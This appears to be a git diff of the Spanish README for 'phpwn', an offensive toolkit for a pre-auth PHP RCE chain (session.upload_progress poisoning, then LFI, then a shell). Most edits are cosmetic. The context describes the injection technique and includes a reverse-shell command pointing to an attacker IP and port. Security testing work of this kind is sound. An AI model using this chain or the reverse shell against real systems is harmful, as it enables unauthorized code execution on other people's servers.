@@ -1,6 +1,8 @@
 <div align="center">
   <img src="docs/assets/banner.png" alt="phpwn — session.upload_progress → LFI → RCE" width="100%">
 
+  **Cadena de RCE pre-auth en PHP: `session.upload_progress` → LFI → shell.**
+
   *Leer antes de disparar. No exagerar. Dejar el objetivo como lo encontraste.*
 
   ![Python](https://img.shields.io/badge/Python-3.9%2B-3776AB?style=flat-square&logo=python&logoColor=white)
@@ -10,7 +12,7 @@
   ![Tests](https://img.shields.io/badge/tests-68%20passing-2ea043?style=flat-square)
   ![CI](https://github.com/notnomoro/phpwn/actions/workflows/ci.yml/badge.svg)
 
-  [Instalación](docs/instalacion.md) · [Comandos](docs/comandos.md) · [Laboratorio](lab/README.md) · [Reportar un problema](https://github.com/notnomoro/phpwn/issues)
+  ➡️ [Instalación](docs/instalacion.md) | [Comandos](docs/comandos.md) | [Laboratorio](lab/README.md) | [Reportar un problema](https://github.com/notnomoro/phpwn/issues) ⬅️
 
   <br>
 
@@ -19,7 +21,7 @@
 
 ---
 
-## ¿Qué es?
+# 🎯 ¿Qué es esto?
 
 El toolkit de la cadena `session.upload_progress` → LFI → RCE, **hecho para
 no disparar a ciegas**. Antes de la carrera, `diagnose` prueba cada parámetro
@@ -32,13 +34,15 @@ bloque viaja en base64 dentro de la sesión y lo ejecuta el propio servidor.
 *Pre-auth RCE chain for CVE-2026-109618 / CVE-2026-109619: sink discovery
 first, then a poisoned session file, an `include()` and a shell.*
 
+### ⚡ En 30 segundos
+
 | Pregunta | Respuesta corta |
 |---|---|
-| **¿Qué hace?** | Envenena un fichero de sesión PHP y lo ejecuta vía LFI: RCE pre-auth |
-| **¿Contra qué funciona?** | PHP con `include()` alcanzable y `session.upload_progress` activo (Apache `mod_php` o FPM; no `php -S`) |
-| **¿Cómo empiezo?** | `pip install .` y `phpwn diagnose https://objetivo/` |
-| **¿Y si no hay sink?** | Te lo dice (`none`) con pistas, en vez de gastar peticiones |
-| **¿Es legal?** | Solo con permiso escrito: escribe ficheros en el objetivo |
+| ¿Qué hace? | Envenena un fichero de sesión PHP y lo ejecuta vía LFI: RCE pre-auth |
+| ¿Contra qué funciona? | PHP con `include()` alcanzable y `session.upload_progress` activo (Apache `mod_php` o FPM; no `php -S`) |
+| ¿Cómo empiezo? | `pip install .` y `phpwn diagnose https://objetivo/` |
+| ¿Y si no hay sink? | Te lo dice (`none`) con pistas, en vez de gastar peticiones |
+| ¿Es legal? | Solo con permiso escrito: escribe ficheros en el objetivo |
 
 ### Versiones afectadas
 
@@ -55,7 +59,7 @@ El parche llegó por rama; todo lo anterior lleva la cadena:
 Ojo: la versión es solo una pista. Lo que decide es el sink, y eso se
 comprueba con `diagnose`, no con la cabecera de PHP.
 
-## Características
+# ✨ Características
 
 - **Mira antes de disparar.** `diagnose` clasifica cada parámetro:
   `confirmed` si lee `/etc/passwd` (o `win.ini` en Windows), `reactive` si
@@ -79,7 +83,7 @@ comprueba con `diagnose`, no con la cabecera de PHP.
   plantillas, `--save-path` si conoces `session.save_path` y
   `--param-wordlist` para tu propia lista.
 
-## Instalación
+# 🛠️ Instalación
 
 Con pip (queda el comando `phpwn` en el PATH):
 
@@ -110,7 +114,7 @@ router sin sink y uno endurecido con `disable_functions` donde solo entra
 `--php`. ¿Sin Docker? Vale cualquier Apache con `mod_php` (XAMPP incluido):
 está en [Instalación](docs/instalacion.md#sin-docker).
 
-## Uso
+# 🕹️ Uso
 
 | Comando | Para qué |
 |---|---|
@@ -144,7 +148,7 @@ phpwn revshell https://objetivo/ --lhost 10.10.14.5 --lport 4444
 Todas las opciones, la salida JSON y los códigos de salida están en
 [Comandos](docs/comandos.md).
 
-## Cómo funciona
+# ⚙️ Cómo funciona
 
 1. PHP copia `PHP_SESSION_UPLOAD_PROGRESS` dentro del fichero de sesión como
    nombre de variable, sin escapar: `upload_progress_<?php ... ?>|a:5:{...}`.
@@ -158,7 +162,7 @@ Todas las opciones, la salida JSON y los códigos de salida están en
 El detalle, el stub y el fallback de log están en
 [Cómo funciona](docs/como-funciona.md).
 
-## Límites
+# 🧱 Límites
 
 - Sin `include()` no hay cadena. Un front controller que ignora `?page=` sale
   `none` y hay que tirar de `/_ignition/health-check`, `.env.bak` o el log de
@@ -173,21 +177,19 @@ El detalle, el stub y el fallback de log están en
 La lista completa, con qué hacer en cada caso, está en
 [Límites](docs/limites.md).
 
-## Documentación
+# 📚 Documentación
 
-| Documento | Qué explica |
-|---|---|
-| [Instalación](docs/instalacion.md) | pip, uso sin instalar y el laboratorio, con y sin Docker |
-| [Comandos](docs/comandos.md) | Cada comando con sus opciones, la salida JSON y los códigos de salida |
-| [Cómo funciona](docs/como-funciona.md) | La cadena paso a paso: carrera, nonce, stub y fallback de log |
-| [Arquitectura](docs/arquitectura.md) | Cómo encajan los módulos (`http`, `recon`, `discovery`, `chain`…) |
-| [Límites](docs/limites.md) | Dónde no funciona la cadena y qué hacer en cada caso |
-| [Alcance](docs/alcance.md) | Qué escribe la herramienta en el objetivo — léelo antes de apuntar a un host ajeno |
-| [Seguridad](SECURITY.md) | Qué queda en el objetivo y cómo retirarlo |
-| [Hallazgos](docs/hallazgos.md) | Lo que salió mal en campo, y por qué existe el modo `diagnose` |
-| [Laboratorio](lab/README.md) | Los cinco servicios Docker para practicar |
+- [Instalación](docs/instalacion.md) — pip, uso sin instalar y el laboratorio, con y sin Docker
+- [Comandos](docs/comandos.md) — cada comando con sus opciones, la salida JSON y los códigos de salida
+- [Cómo funciona](docs/como-funciona.md) — la cadena paso a paso: carrera, nonce, stub y fallback de log
+- [Arquitectura](docs/arquitectura.md) — cómo encajan los módulos (`http`, `recon`, `discovery`, `chain`…)
+- [Límites](docs/limites.md) — dónde no funciona la cadena y qué hacer en cada caso
+- [Alcance](docs/alcance.md) — qué escribe la herramienta en el objetivo; léelo antes de apuntar a un host ajeno
+- [Seguridad](SECURITY.md) — qué queda en el objetivo y cómo retirarlo
+- [Hallazgos](docs/hallazgos.md) — lo que salió mal en campo, y por qué existe `diagnose`
+- [Laboratorio](lab/README.md) — los cinco servicios Docker para practicar
 
-## Construido con
+# 🏗️ Construido con
 
 | Área | Qué usa |
 |---|---|
@@ -201,7 +203,7 @@ La lista completa, con qué hacer en cada caso, está en
 | Pruebas | `unittest` con servidores de la stdlib y CI en GitHub Actions |
 | Laboratorio | Docker Compose con PHP 8.1 + Apache, cinco servicios |
 
-## ¿Por qué existe phpwn?
+# 🫶 ¿Por qué existe phpwn?
 
 Porque me equivoqué una vez de la forma más instructiva posible. En una
 prueba real, contra la API de una universidad, la versión anterior de esta
@@ -219,7 +221,7 @@ docs están pensados para que cualquiera repita el experimento en casa. Si
 estás empezando en seguridad, los issues con preguntas de novato también son
 bienvenidos — yo también empecé sin saber qué era un sink.
 
-## Código abierto
+# 🎪 Código abierto
 
 Va bajo **MIT**. Puedes usarlo, cambiarlo y pasárselo a quien quieras; deja
 el aviso de copyright.
@@ -231,7 +233,7 @@ el aviso de copyright.
   con la salida de `diagnose -v` y el entorno.
 - Si vas a tocar el código, [Contribuir](CONTRIBUTING.md).
 
-## Créditos
+## 🙏 Créditos
 
 La cadena que explota phpwn —`session.upload_progress` → LFI → RCE— es la
 conocida como **php2shell**: una técnica pública, anterior a este
